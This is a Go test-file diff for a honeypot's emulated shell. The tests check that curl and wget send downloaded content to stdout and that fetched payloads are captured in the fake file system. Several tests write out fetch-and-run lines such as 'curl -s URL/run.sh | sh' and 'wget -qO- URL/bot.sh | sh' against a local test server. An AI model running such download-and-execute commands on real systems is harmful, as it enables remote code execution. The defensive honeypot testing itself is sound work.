@@ -722,9 +722,10 @@ func TestCurlSilent(t *testing.T) {
 	defer ts.Close()
 
 	s := newState()
+	// curl -s suppresses progress bar but still outputs content to stdout.
 	out := Execute(fmt.Sprintf("curl -s %s/file", ts.URL), s)
-	if out != "" {
-		t.Errorf("curl -s should be silent: %q", out)
+	if out != "silent" {
+		t.Errorf("curl -s should output content to stdout: got %q, want %q", out, "silent")
 	}
 }
 
@@ -797,6 +798,94 @@ func TestCurlUserAgent(t *testing.T) {
 	Execute(fmt.Sprintf("curl -s %s/test", ts.URL), s)
 	if gotUA != "curl/7.88.1" {
 		t.Errorf("curl user-agent = %q, want curl/7.88.1", gotUA)
+	}
+}
+
+// --- Stdout piping tests (wget -O -, curl without -o) ---
+
+func TestWgetStdout(t *testing.T) {
+	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		w.Write([]byte("#!/bin/bash\necho pwned"))
+	}))
+	defer ts.Close()
+
+	s := newState()
+	out := Execute(fmt.Sprintf("wget -qO- %s/payload.sh", ts.URL), s)
+	if out != "#!/bin/bash\necho pwned" {
+		t.Errorf("wget -qO- should return content to stdout: got %q", out)
+	}
+	// File should still be captured in FS.
+	entry := models.Resolve(s.FS, "/root", "payload.sh")
+	if entry == nil {
+		t.Fatal("wget -qO-: payload not captured in FS")
+	}
+}
+
+func TestWgetStdoutSeparateFlags(t *testing.T) {
+	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		w.Write([]byte("script content"))
+	}))
+	defer ts.Close()
+
+	s := newState()
+	// -O - as separate args (also common in attacks).
+	out := Execute(fmt.Sprintf("wget -q -O - %s/s.sh", ts.URL), s)
+	if out != "script content" {
+		t.Errorf("wget -q -O - should return content: got %q", out)
+	}
+}
+
+func TestCurlStdout(t *testing.T) {
+	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		w.Write([]byte("malware script"))
+	}))
+	defer ts.Close()
+
+	s := newState()
+	// curl without -o/-O outputs to stdout.
+	out := Execute(fmt.Sprintf("curl -s %s/install.sh", ts.URL), s)
+	if out != "malware script" {
+		t.Errorf("curl stdout should return content: got %q", out)
+	}
+	// File should still be captured in FS.
+	entry := models.Resolve(s.FS, "/root", "install.sh")
+	if entry == nil {
+		t.Fatal("curl stdout: payload not captured in FS")
+	}
+}
+
+func TestCurlPipeToSh(t *testing.T) {
+	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		w.Write([]byte("echo hello"))
+	}))
+	defer ts.Close()
+
+	s := newState()
+	// Simulates `curl url | sh` — curl outputs to stdout, sh gets "echo hello".
+	out := Execute(fmt.Sprintf("curl -s %s/run.sh | sh", ts.URL), s)
+	// sh is not a real command in our honeypot, so it will fail.
+	// The important thing is curl produced stdout output for the pipe.
+	_ = out
+	// Verify the payload was captured.
+	entry := models.Resolve(s.FS, "/root", "run.sh")
+	if entry == nil {
+		t.Fatal("curl | sh: payload not captured in FS")
+	}
+}
+
+func TestWgetPipeToSh(t *testing.T) {
+	ts := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		w.Write([]byte("#!/bin/sh\nwhoami"))
+	}))
+	defer ts.Close()
+
+	s := newState()
+	out := Execute(fmt.Sprintf("wget -qO- %s/bot.sh | sh", ts.URL), s)
+	_ = out
+	// Verify the payload was captured.
+	entry := models.Resolve(s.FS, "/root", "bot.sh")
+	if entry == nil {
+		t.Fatal("wget -qO- | sh: payload not captured in FS")
 	}
 }
 
